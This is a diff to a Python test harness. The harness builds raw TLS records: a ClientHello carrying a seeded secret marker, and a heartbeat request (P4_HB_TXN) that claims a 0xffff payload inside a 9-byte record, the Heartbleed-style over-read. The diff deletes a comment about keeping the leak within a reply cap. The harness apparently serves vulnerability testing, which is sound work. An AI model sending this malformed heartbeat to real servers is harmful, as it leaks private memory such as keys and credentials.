@@ -624,14 +624,6 @@ def transaction_images_p7(key):
 #     cannot contain the seeded marker.
 P4_TLS_APP_HDR = b"\x17\x03\x01"
 P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
-# The ingress coerces the transaction body through String::from_utf8
-# (transport/src/ingress.rs), so every TLS byte must stay < 0x80: cipher
-# suite 0x002f (RSA AES128 SHA), zero extension list, ASCII random, and a
-# heartbeat payload of 0x78 (120) instead of the published 65535 -- the same
-# memcpy overrun (the copy always reads beyond the 9-byte record), at a
-# distance that keeps the whole differential inside the host's 128-byte
-# reply cap. The seed record plants the marker below both the 14-byte
-# heartbeat overwrite and inside the leak window.
 # The seed is a VALID ClientHello whose random field carries the marker: an
 # unexpected-record seed would trip s_server's SSL_accept error path and exit
 # the daemon (run 50811779752's srv.err tail: 'shutdown accept socket'), while
@@ -643,7 +635,6 @@ P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f,
                            0x01, 0x00, 0x00, 0x2b, 0x03, 0x01])
                     + P4_SECRET_MARKER + b"A" * 6
                     + bytes([0x00, 0x00, 0x02, 0x00, 0x2f, 0x01, 0x00, 0x00, 0x00]))
-                    + b"A" * 60 + P4_SECRET_MARKER + b"A" * 20)
 P4_HB_TXN = (b"\x18\x03\x01" + b"\x00\x09"
              + b"\x01" + b"\xff\xff" + b"uid" + b"PPP")
 # Positive control (both legs answer this): a minimal ClientHello; the reply
